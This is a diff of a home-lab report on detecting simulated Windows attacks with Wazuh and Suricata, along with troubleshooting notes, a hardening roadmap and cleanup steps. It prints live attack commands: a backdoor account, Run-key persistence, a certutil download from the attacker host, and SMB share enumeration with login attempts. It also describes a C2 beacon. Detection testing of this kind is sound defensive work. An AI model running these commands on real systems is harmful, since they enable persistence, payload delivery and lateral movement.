+- [`09_local_account_creation.ps1`](../attacks/09_local_account_creation.ps1): `net user backdoor P@ssw0rd123! /add` — matched Event `4688` + native Event `4720`.
+- More: [win10 cmd](../screenshots/attack9-win10-net-user-cmd.png) · [100105 terminal](../screenshots/attack9-terminal-rule-100105.png)
 
----
+![Attack 9 — Rule 100105 local account creation](../screenshots/attack9-dashboard-rule-100105.png)
 
-### Attack 10 — Registry Run-Key Persistence (`T1547.001`) · **Completed**
+### Attack 10 — Registry Run-Key Persistence (`T1547.001`) · Sysmon EID `13`
+- [`10_registry_run_key.ps1`](../attacks/10_registry_run_key.ps1): `reg add "HKCU\Software\Microsoft\Windows\CurrentVersion\Run" /v "WazuhTestPersist" /t REG_SZ /d "C:\Windows\System32\calc.exe" /f` — triggered `92302` (L6), `92041` (L10), custom `100106` (L12).
+- More: [win10 cmd](../screenshots/attack10-win10-reg-add-cmd.png)
 
-- **Commands Used** ([`10_registry_run_key.ps1`](../attacks/10_registry_run_key.ps1)):
-  ```powershell
-  reg add "HKCU\Software\Microsoft\Windows\CurrentVersion\Run" /v "WazuhTestPersist" /t REG_SZ /d "C:\Windows\System32\calc.exe" /f
-  reg query "HKCU\Software\Microsoft\Windows\CurrentVersion\Run" /v "WazuhTestPersist"
-  ```
-- **What Happens If Undetected:** Writing executables to `HKCU\...\CurrentVersion\Run` requires no administrator rights and silently relaunches attacker tooling every time the targeted user logs in — surviving reboots and remaining hidden from casual inspection of Startup folders.
-- **Detection:** Sysmon Event ID `13` triggered built-in Rules **`92302`** (Level `6`, `sysmon_eid13_detections`, MITRE `T1547.001`) and **`92041`** (Level `10`, `sysmon_eid1_detections`), capturing the exact `targetObject` (`...\Run\WazuhTestPersist`) and value (`C:\Windows\System32\calc.exe`). Custom Rule **`100106`** (Level `12`, `if_group sysmon_eid13_detections|sysmon_event_13`) elevates Run-key writes to high severity.
-- **Additional Evidence:** [win10 reg add cmd](../screenshots/attack10-win10-reg-add-cmd.png)
+![Attack 10 — Sysmon Event ID 13 Run-key alert](../screenshots/attack10-terminal-sysmon-eid13.png)
 
-![Attack 10 proof — Sysmon Event ID 13 alerts showing targetObject and value](../screenshots/attack10-terminal-sysmon-eid13.png)
+### Attack 11b — Ingress Tool Transfer via `certutil.exe` (`T1105`) · Rule `100109` (Level `12`)
+- [`11b_certutil_download.ps1`](../attacks/11b_certutil_download.ps1): `certutil.exe -urlcache -split -f http://192.168.100.204/payload.txt C:\Windows\Temp\payload.txt` — 4 alerts logged.
+- More: [win10 + kali cmds](../screenshots/attack11-win10-kali-beacon-and-certutil.png) · [`archives.json` + 100109 terminal](../screenshots/attack11-terminal-archives-and-rule-100109.png)
+
+![Attack 11b — Rule 100109 certutil download](../screenshots/attack11-dashboard-rule-100109.png)
+
+### Attack 12 — SMB Lateral Movement (`T1021.002`, `T1135`) · Rule `100110` (Level `10`) + Suricata `sid:1000001`
+- [`12_smb_lateral_movement.sh`](../attacks/12_smb_lateral_movement.sh): `nmap -p 445 --script smb-enum-shares 192.168.100.81` + `smbclient` auth tests against `ADMIN$` and `C$`.
+- More: [100110 terminal](../screenshots/attack12-terminal-rule-100110.png)
+
+![Attack 12 — Rule 100110 SMB failed network logons](../screenshots/attack12-dashboard-rule-100110.png)
 
 ---
 
-### Attack 11b — Ingress Tool Transfer via `certutil.exe` (`T1105`) · **Completed**
+## 7. Limitations & Future Work
 
-*(Replaces blocked Attack 11a — see [Section 4](#4-troubleshooting-case-study--attack-11a-sysmon-event-id-3-rule-null) below.)*
-
-- **Commands Used** ([`11b_certutil_download.ps1`](../attacks/11b_certutil_download.ps1)):
-  ```bash
-  # On kali-attacker (192.168.100.204)
-  echo "wazuh-attack11-test" > payload.txt
-  sudo python3 -m http.server 80
-  ```
-  ```powershell
-  # On win10-victim (192.168.100.81)
-  certutil.exe -urlcache -split -f http://192.168.100.204/payload.txt C:\Windows\Temp\payload.txt
-  Get-Content C:\Windows\Temp\payload.txt
-  ```
-- **What Happens If Undetected:** Attackers routinely abuse signed Windows *Living-off-the-Land Binaries* (LOLBins) like `certutil.exe` to bypass application allowlisting and fetch second-stage implants, credential dumpers, or ransomware directly from attacker-controlled HTTP servers.
-- **Detection:** Custom Rule `100109` (Level `12`, `if_sid 67027`, MITRE `T1105`) generated **4 alerts** capturing the exact `certutil.exe` command line, attacker URL (`http://192.168.100.204/payload.txt`), and destination path (`C:\Windows\Temp\payload.txt`).
-- **Additional Evidence:** [win10 + kali commands](../screenshots/attack11-win10-kali-beacon-and-certutil.png) · [archives.json + rule 100109 terminal](../screenshots/attack11-terminal-archives-and-rule-100109.png)
-
-![Attack 11 proof — Custom Rule 100109 alerts for certutil.exe download](../screenshots/attack11-dashboard-rule-100109.png)
+- **PoC Sensor Placement:** Suricata ran directly on `kali-attacker` as a proof-of-concept sensor. In a realistic SOC design, deploy a **dedicated passive sensor VM** receiving mirrored/SPAN traffic from the virtual switch so attackers cannot tamper with or blind their own monitor.
+- **Full-Port Scan Signature:** `sid:1000001` specifically detects TCP/445 SYN scans. Adding a generalized port-sweep threshold rule (or Enabling Emerging Threats ruleset) would close Attack 2's full `-p-` scan gap completely.
+- **Additional Hardening:**
+  - Wrap Suricata SIDs in custom Wazuh child rules (`<if_sid>86601</if_sid>`) to raise priority from Level `3` to `10`–`12`.
+  - Fix the Sysmon EID `3` parent-rule mapping (`61605` / `sysmon_event3`) and validate with `wazuh-logtest`.
+  - Enable Sensitive Privilege Use auditing (`Event 4673`), VirusTotal hash enrichment for FIM, `4625` brute-force aggregation rules, and WDAC/AppLocker restrictions on `certutil.exe`.
 
 ---
 
-### Attack 12 — SMB Lateral Movement & Share Enumeration (`T1021.002`, `T1135`) · **Completed**
+## 8. Cleanup Checklist & Disclaimer
 
-- **Commands Used** ([`12_smb_lateral_movement.sh`](../attacks/12_smb_lateral_movement.sh)):
-  ```bash
-  nmap -p 445 --script smb-enum-shares 192.168.100.81
-  smbclient -L //192.168.100.81 -N
-  smbclient //192.168.100.81/ADMIN\$ -U bercht%WrongPass123! -c "exit"
-  smbclient //192.168.100.81/ADMIN\$ -U Administrator%WrongPass123! -c "exit"
-  smbclient //192.168.100.81/C\$ -U backdoor%WrongPass123! -c "exit"
-  ```
-- **What Happens If Undetected:** Open SMB (`445/tcp`) with accessible admin shares (`ADMIN$`, `C$`) enables attackers to enumerate network assets, spray credentials, transfer payloads across hosts, and execute remote services laterally across an entire enterprise LAN.
-- **Detection:** Custom Rule `100110` (Level `10`, `if_sid 60122`, MITRE `T1021.002` / `T1135`) fired **3 alerts** on Windows Event ID `4625` (`logonType: 3`), attributing all failed attempts against `bercht`, `Administrator`, and `backdoor` to `192.168.100.204`.
-- **Additional Evidence:** [rule 100110 terminal](../screenshots/attack12-terminal-rule-100110.png)
+- **`win10-victim`:** Delete `backdoor` user, `HKCU\...\Run\WazuhTestPersist`, scheduled task `WindowsUpdater`, `C:\Windows\Temp\payload.txt`, and `certutil` cache.
+- **`kali-attacker`:** Restore `/etc/crontab.bak` and remove `~/payload.txt`.
+- **`bercht-2009`:** Confirm `logall_json` is set to `no` in `/var/ossec/etc/ossec.conf`.
 
-![Attack 12 proof — Custom Rule 100110 alerts for SMB failed network logons](../screenshots/attack12-dashboard-rule-100110.png)
-
----
-
-## 4. Troubleshooting Case Study — Attack 11a (Sysmon Event ID 3 `rule: null`)
-
-### Scenario
-The original Attack 11 ([`11a_c2_beacon_powershell.ps1`](../attacks/11a_c2_beacon_powershell.ps1)) simulated a PowerShell HTTP C2 beacon (`T1071.001`) calling `http://192.168.100.204/beacon` every 15 seconds for 6 iterations from `win10-victim` to a `python3 -m http.server 80` listener on `kali-attacker`.
-
-### Investigation & Root Cause
-1. Sysmon Event ID `3` successfully logged all outbound TCP connections locally on `win10-victim`.
-2. Custom correlation Rules `100107` (Level `3`) and `100108` (Level `12`) never fired in `alerts.json`.
-3. Temporarily enabling `<logall_json>yes</logall_json>` in `/var/ossec/etc/ossec.conf` confirmed that the events **did arrive** at `bercht-2009` inside `/var/ossec/logs/archives/archives.json`:
-   ```json
-   {
-     "rule": null,
-     "level": null,
-     "groups": null,
-     "eventID": "3",
-     "image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
-     "dstIp": "192.168.100.204"
-   }
-   ```
-4. **Root Cause:** No base decoder/parent rule matched this Sysmon Event ID `3` payload (`rule`, `level`, and `groups` all evaluated to `null`), preventing child rules `100107`/`100108` from evaluating.
-
-### Resolution & Verification
-- Reverted `<logall_json>no</logall_json>` immediately to prevent unbounded disk growth from archive logging.
-- Validated rule syntax with `sudo /var/ossec/bin/wazuh-analysisd -t` and restarted `wazuh-manager`.
-- Pivoted Attack 11 to the reliable Event ID `4688` LOLBin technique **Attack 11b (`certutil.exe`, `T1105`)**, verifying detection via Rule `100109`.
-- Evidence captured in [`screenshots/attack11-terminal-archives-and-rule-100109.png`](../screenshots/attack11-terminal-archives-and-rule-100109.png).
-
----
-
-## 5. Cleanup & Hardening Recommendations
-
-### Lab Artifact Cleanup Checklist
-Run these commands to return the lab endpoints to a clean baseline:
-
-- **`win10-victim` (elevated PowerShell):**
-  ```powershell
-  net user backdoor /delete
-  reg delete "HKCU\Software\Microsoft\Windows\CurrentVersion\Run" /v "WazuhTestPersist" /f
-  schtasks /delete /tn "WindowsUpdater" /f
-  Remove-Item C:\Windows\Temp\payload.txt -Force -ErrorAction SilentlyContinue
-  certutil.exe -urlcache -split -f http://192.168.100.204/payload.txt delete
-  ```
-- **`kali-attacker`:**
-  ```bash
-  sudo mv /etc/crontab.bak /etc/crontab
-  rm -f ~/payload.txt
-  ```
-- **`bercht-2009` (`wazuh-server`):**
-  ```bash
-  # Confirm logall_json is disabled to preserve disk space
-  grep -E "logall(_json)?" /var/ossec/etc/ossec.conf
-  ```
-
-### Defensive Hardening Roadmap
-
-| Gap / Finding | Recommended Control |
-| :--- | :--- |
-| Inbound TCP SYN scan blind spot (Attack 2) | Deploy **Suricata** IDS integrated with Wazuh, or enable Windows Firewall dropped-packet logging with burst correlation rules. |
-| Sysmon Event ID 3 `rule: null` (Attack 11a) | Verify Sysmon EventChannel parent rules (`61605` / `sysmon_event3`) or match directly on `win.system.eventID` in custom rules, then test with `wazuh-logtest`. |
-| Event ID `4673` not logged by default (Attack 4) | Enable Sensitive Privilege Use auditing: `auditpol /set /subcategory:"Sensitive Privilege Use" /success:enable /failure:enable`. |
-| Unenriched file hashes (Attack 5) | Enable Wazuh **VirusTotal** integration for automatic hash reputation lookups on `syscheck` alerts. |
-| Individual `4625` alerts without aggregation (Attack 3 / 12) | Add a frequency/timeframe correlation rule aggregating repeated Event `4625` failures from the same `srcIp` into a single high-severity incident. |
-| LOLBin & SMB exposure (Attacks 11b / 12) | Restrict `certutil.exe` outbound access via WDAC/AppLocker, disable legacy SMBv1/anonymous shares, and segment admin shares behind host firewall rules. |
-
----
-
-## 6. Disclaimer
-
-> All attacks documented in this report were executed strictly inside an **isolated, private virtual lab** against systems owned by the author. **No external networks or third-party systems were targeted.** Scripts are provided solely for educational and defensive validation purposes.
+> **Disclaimer:** All activity was performed strictly inside an **isolated, private virtual lab** on systems owned by the author. **No external networks were targeted.**
